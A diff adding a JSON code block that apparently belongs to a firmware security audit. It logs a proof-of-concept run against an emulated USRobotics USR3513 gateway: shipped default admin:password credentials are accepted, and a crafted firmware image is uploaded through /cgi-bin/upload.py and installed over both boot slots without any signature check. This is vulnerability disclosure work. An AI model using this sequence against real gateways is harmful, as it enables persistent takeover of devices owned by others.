@@ -1,0 +1,23 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/USRobotics/USR3513_Courier_4G_LTE_Cat_1_Cellular_Gateway_FW_0153_Intel___B15-07/image/4_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  7,
+  [
+   9,
+   10
+  ],
+  13,
+  [
+   14,
+   15
+  ],
+  [
+   19,
+   22
+  ]
+ ],
+ "title": "Full-system QEMU, unmodified USR3513 FW 0153 - default admin/password accepted, crafted firmware accepted by upload.py",
+ "code": "# Full-system QEMU 10.2.1: qemu-system-i386 -machine pc,accel=tcg -cpu qemu32 -m 1024, vendor bzImage\n# (Linux 3.14.28-ltsi-yocto-standard, i686) + vendor initramfs/rootfs from USR3513-0153-1640326108.zip;\n# SD card = sdhci-pci with a FAT32 image holding the 5 package files; NIC = usb-net into br0 192.168.10.250\n# PoC sent from the host through 127.0.0.1:18057 -> 192.168.10.250:80 on 2026-12-28 16:55:20 GMT\n# (stage1_http_poc.txt; the --firmware path is abbreviated here)\n\n$ python3 poc_upload.py --host 127.0.0.1 --port 18057 --host-header 192.168.10.250 --firmware .../poc_fw.zip\n[*] target http://127.0.0.1:18057  (USR3513 web UI)\n[1] GET /config/index.shtml without credentials\n    < 401\n    < WWW-Authenticate: Basic realm=\"Password protected area\"\n[2] GET /config/index.shtml with a wrong password (admin:wrong-password)\n    < 401\n[3] GET /config/index.shtml with the shipped default credentials (admin:password)\n    < 200\n    < Content-Length: 10905\n[*] summary: no-credentials=401, wrong-password=401, default-credentials=200\n[4] POST .../poc_fw.zip to /cgi-bin/upload.py as admin (62614158 bytes)\n    < 200\n    body: 5189 bytes, sha256 39b66219e065fe86...\n    sent 62614158 bytes in 69.9 s (0.90 MB/s)\n[+] the device accepted the crafted package; writefw.sh now extracts it over both boot\n    slots (/media/realroot and /media/realroot/bootp1) and reboots into it - no\n    signature or hash was ever checked.\n"
+}
